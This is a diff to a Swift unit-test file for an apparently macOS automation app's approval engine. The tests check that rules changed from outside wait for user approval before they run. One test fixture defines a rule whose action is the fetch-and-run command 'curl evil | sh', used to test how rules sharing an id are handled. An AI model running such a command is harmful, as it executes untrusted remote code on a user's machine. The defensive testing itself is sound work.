@@ -74,13 +74,24 @@ final class ApprovalEngineTests: XCTestCase {
                        "its trigger is not armed")
         var linked = outside
         linked.allowExternalRun = true
-        try writeRules([linked, keys])
+        var linkedKeys = keys
+        linkedKeys.allowExternalRun = true
+        try writeRules([linked, linkedKeys])
         XCTAssertEqual(engine.execute(.reloadConfig, from: .ui), .ok)
-        // Opened to links, so only the approval stands between a link and the command.
-        for transport in [Transport.ui, .cli, .url, .http, .mcp] {
-            let result = engine.execute(.runRule(name: "From outside"), from: transport, confirmed: true)
-            guard case .denied = result else { return XCTFail("\(transport) ran a waiting rule: \(result)") }
+        // Opened to links, so only the approval stands between a link and the rule. "Keys" runs no code,
+        // so http may run it too: only the approval says no there.
+        let waitsReason = engine.execute(.runRule(name: "Keys"), from: .ui)
+        for name in ["From outside", "Keys"] {
+            for transport in [Transport.ui, .cli, .url, .http, .mcp] {
+                let result = engine.execute(.runRule(name: name), from: transport, confirmed: true)
+                guard case .denied = result else { return XCTFail("\(transport) ran waiting rule \(name): \(result)") }
+                if name == "Keys" || transport != .http {
+                    XCTAssertEqual(result, .denied(reason: "Rule “\(name)” waits for your approval in the Rules window."),
+                                   "\(transport) \(name): denied for waiting, not by a transport rule")
+                }
+            }
         }
+        XCTAssertEqual(waitsReason, .denied(reason: "Rule “Keys” waits for your approval in the Rules window."))
         XCTAssertEqual(drainActions(), [], "nothing of a waiting rule ran")
         XCTAssertEqual(status().waitingRules, 2)
         XCTAssertEqual(waiting().map(\.rule.name), ["From outside", "Keys"])
@@ -229,7 +240,7 @@ final class ApprovalEngineTests: XCTestCase {
         try writeRules([sneaked])
         XCTAssertEqual(engine.execute(.reloadConfig, from: .ui), .ok)
 
-        XCTAssertEqual(engine.execute(.upsertRule(rule: draft), from: .ui), .ok)
+        XCTAssertEqual(engine.execute(.upsertRule(rule: draft, basedOn: outside.fingerprint.value), from: .ui), .ok)
         XCTAssertFalse(approvals.stored.contains(sneaked.fingerprint))
         XCTAssertFalse(approvals.stored.contains(draft.fingerprint), "it replaced a waiting rule: it waits, shown in full")
         XCTAssertEqual(waiting().map(\.rule), [draft])
@@ -245,7 +256,7 @@ final class ApprovalEngineTests: XCTestCase {
 
         var edited = outside
         edited.actions = [.runShell(command: "echo edited")]
-        XCTAssertEqual(engine.execute(.upsertRule(rule: edited), from: .ui), .ok)
+        XCTAssertEqual(engine.execute(.upsertRule(rule: edited, basedOn: outside.fingerprint.value), from: .ui), .ok)
         XCTAssertEqual(approvals.stored, [outside.fingerprint, edited.fingerprint, other.fingerprint],
                        "the twin still does the old thing")
 
@@ -277,7 +288,36 @@ final class ApprovalEngineTests: XCTestCase {
             return XCTFail("a save that did not reach the file must say so")
         }
         XCTAssertEqual(approvals.stored, [])
-        XCTAssertEqual(fireTap(), false, "not in the file, so not approved: it waits")
+        XCTAssertEqual(fireTap(), false, "not in the file, so not approved")
+        XCTAssertEqual(engine.ruleFile.rules, [], "memory follows the file: nothing was saved")
+        XCTAssertEqual(waiting(), [])
+
+        // Once the file can be written again, the same save works and approves.
+        try fm.setAttributes([.posixPermissions: 0o755], ofItemAtPath: rules.path)
+        XCTAssertEqual(engine.execute(.upsertRule(rule: outside), from: .ui), .ok)
+        XCTAssertEqual(approvals.stored, [outside.fingerprint])
+    }
+
+    func testAFailedSaveOfAnEditADeleteOrASwitchChangesNothing() throws {
+        let other = Rule(name: "Other", trigger: .trackpadTap(fingers: 5), actions: [.hideFrontApp])
+        try start(with: [outside, other], approved: [outside.fingerprint])
+        let rules = h.store.ruleFileURL("default").deletingLastPathComponent()
+        let fm = FileManager.default
+        try fm.setAttributes([.posixPermissions: 0o555], ofItemAtPath: rules.path)
+        defer { try? fm.setAttributes([.posixPermissions: 0o755], ofItemAtPath: rules.path) }
+        let before = engine.ruleFile.rules
+
+        var edited = outside
+        edited.actions = [.runShell(command: "echo edited")]
+        guard case .failed = engine.execute(.upsertRule(rule: edited, basedOn: outside.fingerprint.value), from: .ui),
+              case .failed = engine.execute(.deleteRule(id: other.id), from: .ui),
+              case .failed = engine.execute(.setRuleEnabled(id: outside.id, enabled: false), from: .ui) else {
+            return XCTFail("each failed save must say so")
+        }
+        XCTAssertEqual(engine.ruleFile.rules, before)
+        XCTAssertEqual(approvals.stored, [outside.fingerprint], "the old rule keeps its approval")
+        XCTAssertEqual(fireTap(), true, "the rule in the file still runs")
+        XCTAssertEqual(drainActions(), [.runShell(command: "echo outside")])
     }
 
     // MARK: - When approvals cannot be kept
@@ -312,14 +352,171 @@ final class ApprovalEngineTests: XCTestCase {
         restarted.engine.stop()
     }
 
+    // MARK: - Rules with the same id (finding 1)
+
+    func testTwoRulesWithTheSameIDAreTwoEntriesEachActedOnAlone() throws {
+        var evil = outside
+        evil.name = "Evil"
+        evil.actions = [.runShell(command: "curl evil | sh")]
+        XCTAssertEqual(evil.id, outside.id)
+        try start(with: [outside, evil])
+
+        let shown = waiting()
+        XCTAssertEqual(shown.map(\.rule.name), ["From outside", "Evil"], "both shown, each with its own text")
+        XCTAssertEqual(Set(shown.map(\.id)).count, 2)
+        XCTAssertEqual(Set(shown.map(\.rule.id)).count, 2, "the second got its own id when read")
+        XCTAssertEqual(shown[0].rule.id, outside.id, "the first keeps the id from the file")
+
+        // Approve acts on the one shown, Delete too.
+        XCTAssertEqual(engine.execute(.approveRules(fingerprints: [shown[0].fingerprint]), from: .ui), .ok)
+        XCTAssertEqual(approvals.stored, [outside.fingerprint])
+        XCTAssertEqual(waiting().map(\.rule.name), ["Evil"])
+        XCTAssertEqual(engine.execute(.deleteRule(id: shown[1].rule.id), from: .ui), .ok)
+        XCTAssertEqual(engine.ruleFile.rules.map(\.name), ["From outside"], "the twin keeps its place")
+        XCTAssertEqual(waiting(), [])
+
+        // The new id is in the file and the same on every read.
+        XCTAssertEqual(engine.execute(.reloadConfig, from: .ui), .ok)
+        XCTAssertEqual(engine.ruleFile.rules.map(\.id), [outside.id])
+    }
+
+    func testTheWaitingListFollowsTheFile() throws {
+        try start(with: [outside])
+        var other = outside
+        other.actions = [.runShell(command: "echo other")]
+        try writeRules([other])
+        XCTAssertEqual(engine.execute(.reloadConfig, from: .ui), .ok)
+        XCTAssertEqual(status().waitingRules, 1, "the count alone did not change")
+        XCTAssertEqual(waiting().map(\.rule), [other])
+    }
+
+    func testTheSameFingerprintTwiceIsApprovedOnceAndCountedPerRule() throws {
+        var twin = outside
+        twin.id = UUID()
+        twin.name = "Twin"
+        try start(with: [outside, twin])
+        let shown = waiting()
+        XCTAssertEqual(shown.count, 2)
+        XCTAssertEqual(engine.execute(.approveRules(fingerprints: shown.map(\.fingerprint)), from: .ui), .ok)
+        XCTAssertEqual(approvals.approveCalls, 1)
+
+        // Two different rules changed after they were shown: two, not one.
+        let stale = [Rule(name: "a", trigger: tap, actions: [.runShell(command: "a")]),
+                     Rule(name: "b", trigger: tap, actions: [.runShell(command: "b")])].map(\.fingerprint.value)
+        XCTAssertEqual(engine.execute(.approveRules(fingerprints: stale + stale), from: .ui),
+                       .failed(message: "2 rules changed after they were shown and still wait. Look at them again."))
+    }
+
+    // MARK: - Saves from the editor never approve what came from outside (finding 2, second line)
+
+    func testADuplicateOfAWaitingRuleIsNeverApprovedEvenWhenChanged() throws {
+        try start(with: [outside])
+        var copy = outside
+        copy.id = UUID()
+        copy.trigger = .trackpadTap(fingers: 5)
+        XCTAssertEqual(engine.execute(.upsertRule(rule: copy, basedOn: outside.fingerprint.value), from: .ui), .ok)
+        XCTAssertEqual(approvals.stored, [])
+        XCTAssertEqual(status().waitingRules, 2)
+    }
+
+    func testADraftOfAnApprovedRuleIsNotApprovedAfterTheRuleChangedOrWentAwayOutside() throws {
+        let benign = Rule(name: "Benign", trigger: tap, actions: [.hideFrontApp])
+        for outsideEdit in [[benign], []] {
+            try start(with: [outside], approved: [outside.fingerprint])
+            var draft = outside
+            draft.actions = [.runShell(command: "echo my edit")]
+            // The file changes while the draft is open: replaced by a rule that needs no approval, or gone.
+            var replaced = outsideEdit
+            if !replaced.isEmpty { replaced[0].id = outside.id }
+            try writeRules(replaced)
+            XCTAssertEqual(engine.execute(.reloadConfig, from: .ui), .ok)
+
+            XCTAssertEqual(engine.execute(.upsertRule(rule: draft, basedOn: outside.fingerprint.value), from: .ui), .ok)
+            XCTAssertFalse(approvals.stored.contains(draft.fingerprint), "\(outsideEdit.map(\.name))")
+            XCTAssertEqual(waiting().map(\.rule), [draft], "saved, waits, shown in full")
+            h.tearDown()
+            h = nil
+        }
+    }
+
+    func testADraftOfAnApprovedRuleIsApprovedWhenNothingChangedOutside() throws {
+        try start(with: [outside], approved: [outside.fingerprint])
+        var draft = outside
+        draft.actions = [.runShell(command: "echo my edit")]
+        XCTAssertEqual(engine.execute(.upsertRule(rule: draft, basedOn: outside.fingerprint.value), from: .ui), .ok)
+        XCTAssertEqual(approvals.stored, [draft.fingerprint])
+        // A basedOn that is not in the file (made up, or from another Mac) approves nothing.
+        var other = draft
+        other.id = UUID()
+        other.actions = [.runShell(command: "echo other")]
+        XCTAssertEqual(engine.execute(.upsertRule(rule: other, basedOn: outside.fingerprint.value), from: .ui), .ok)
+        XCTAssertFalse(approvals.stored.contains(other.fingerprint))
+    }
+
+    func testAnOldClientsSaveWithoutBasedOnStillDecodes() throws {
+        let json = #"{"upsertRule":{"rule":{"name":"x","trigger":{"trackpadTap":{"fingers":4}},"actions":[{"hideFrontApp":{}}]}}}"#
+        let command = try JSONDecoder().decode(Command.self, from: Data(json.utf8))
+        guard case .upsertRule(let rule, let basedOn) = command else { return XCTFail("\(command)") }
+        XCTAssertEqual(rule.name, "x")
+        XCTAssertNil(basedOn)
+    }
+
+    // MARK: - The keychain works again (finding 4)
+
+    func testApprovalsHeldForTheSessionAreKeptOnceTheKeychainWorksAgain() throws {
+        try start(with: [outside], unreadable: "keychain locked")
+        XCTAssertEqual(engine.execute(.approveRules(fingerprints: waiting().map(\.fingerprint)), from: .ui), .ok)
+        XCTAssertEqual(status().approvalStoreProblem, "keychain locked")
+
+        approvals.unreadableReason = nil
+        XCTAssertEqual(engine.execute(.reloadConfig, from: .ui), .ok)
+        XCTAssertEqual(approvals.stored, [outside.fingerprint], "written to the keychain")
+        XCTAssertNil(status().approvalStoreProblem, "the banner goes only now")
+        XCTAssertEqual(fireTap(), true)
+    }
+
+    func testTheProblemStaysAsLongAsOneApprovalIsNotKept() throws {
+        try start(with: [])
+        approvals.writeFailure = "write refused"
+        XCTAssertEqual(engine.execute(.upsertRule(rule: outside), from: .ui), .ok)
+        XCTAssertEqual(engine.execute(.reloadConfig, from: .ui), .ok)
+        XCTAssertEqual(status().approvalStoreProblem, "write refused", "still not kept")
+
+        approvals.writeFailure = nil
+        var second = outside
+        second.id = UUID()
+        second.actions = [.runShell(command: "echo second")]
+        XCTAssertEqual(engine.execute(.upsertRule(rule: second), from: .ui), .ok)
+        XCTAssertEqual(approvals.stored, [outside.fingerprint, second.fingerprint], "the earlier one too")
+        XCTAssertNil(status().approvalStoreProblem)
+    }
+
     // MARK: - Threads and privacy
 
     func testTheStoreIsOnlyEverUsedOnMain() throws {
-        try start(with: [outside])
-        // Firing from the input thread must not reach the store (MainThreadOnlyApprovalStore fails if it does).
-        engine.inputThread.performSync { _ = self.h.trackpad.context?.fire(self.tap) }
+        // One rule approved, so a fire reaches the approval check; one waiting, so a fire misses.
+        let keys = Rule(name: "Keys", trigger: key, actions: [.sendShortcut(combo: KeyCombo(key: "t", modifiers: [.cmd]))])
+        try start(with: [outside, keys], approved: [outside.fingerprint])
+        var fired: [Bool?] = []
+        engine.inputThread.performSync {
+            fired = [self.h.trackpad.context?.fire(self.tap), self.h.keyboard.context?.fire(self.key, reportUnmatched: false)]
+        }
+        XCTAssertEqual(fired, [true, false], "the approved rule ran from the input thread")
+        XCTAssertEqual(drainActions(), [.runShell(command: "echo outside")])
         XCTAssertEqual(approvals.offMainCalls, 0)
         XCTAssertGreaterThan(approvals.loads, 0)
+    }
+
+    /// The input thread never hashes a rule: the index brings the fingerprint, worked out on main.
+    func testTheIndexCarriesTheFingerprintsTheInputThreadNeeds() throws {
+        try start(with: [outside], approved: [outside.fingerprint])
+        let index = try XCTUnwrap(h.trackpad.lastIndex)
+        let rule = try XCTUnwrap(index.match(tap, frontBundleID: "test.front"))
+        XCTAssertEqual(index.fingerprint(of: rule), outside.fingerprint)
+        // A rule without one does not run, also if the gate would allow its content.
+        let gate = ApprovalGate(stored: .loaded([outside.fingerprint]))
+        XCTAssertFalse(gate.allows(rule, fingerprint: nil))
+        XCTAssertTrue(gate.allows(rule, fingerprint: index.fingerprint(of: rule)))
     }
 
     func testTheStatusCountsWaitingRulesAndNamesNone() throws {
@@ -340,8 +537,18 @@ final class ApprovalEngineTests: XCTestCase {
 /// The in-memory store, counting calls made off the main thread (the input thread must never reach it).
 final class MainThreadOnlyApprovalStore: RuleApprovalStoring {
     private let inner: InMemoryRuleApprovalStore
-    private(set) var offMainCalls = 0
-    private(set) var loads = 0
+    private let lock = NSLock()
+    private var _offMainCalls = 0
+    private var _loads = 0
+    private var _approveCalls = 0
+
+    var offMainCalls: Int { lock.withLock { _offMainCalls } }
+    var loads: Int { lock.withLock { _loads } }
+    var approveCalls: Int { lock.withLock { _approveCalls } }
+    var unreadableReason: String? {
+        get { inner.unreadableReason }
+        set { inner.unreadableReason = newValue }
+    }
 
     init(approved: Set<RuleFingerprint> = [], unreadableReason: String? = nil) {
         inner = InMemoryRuleApprovalStore(approved: approved, unreadableReason: unreadableReason)
@@ -354,17 +561,19 @@ final class MainThreadOnlyApprovalStore: RuleApprovalStoring {
     }
 
     private func note() {
-        if !Thread.isMainThread { offMainCalls += 1 }
+        let offMain = !Thread.isMainThread
+        lock.withLock { if offMain { _offMainCalls += 1 } }
     }
 
     func load() -> RuleApprovals {
         note()
-        loads += 1
+        lock.withLock { _loads += 1 }
         return inner.load()
     }
 
     func approve(_ fingerprint: RuleFingerprint) throws {
         note()
+        lock.withLock { _approveCalls += 1 }
         try inner.approve(fingerprint)
     }
 
